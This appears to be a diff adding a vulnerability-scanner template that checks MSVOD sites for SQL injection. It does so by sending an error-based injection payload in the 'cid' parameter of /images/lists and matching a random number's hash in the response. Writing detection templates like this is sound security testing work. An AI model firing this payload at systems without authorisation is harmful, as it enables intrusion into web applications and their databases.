@@ -1,0 +1,20 @@
+id: msvod-sqli
+info:
+    name: msvod-sqli
+    author: xlens
+    severity: high
+    reference:
+        - https://github.com/jinqi520
+    tags: xlens-seed,msvod-sqli
+variables:
+    r1: '{{rand_int(800000000,1000000000)}}'
+http:
+    - id: r0
+      method: GET
+      path:
+        - '{{BaseURL}}/images/lists?cid=1 ) ORDER BY 1 desc,extractvalue(rand(),concat(0x7c,md5({{r1}}))) desc --+a'
+      matchers-condition: and
+      matchers:
+        - type: dsl
+          dsl:
+            - contains(body, to_string(substr(md5(to_string(r1)), 0, 31)))
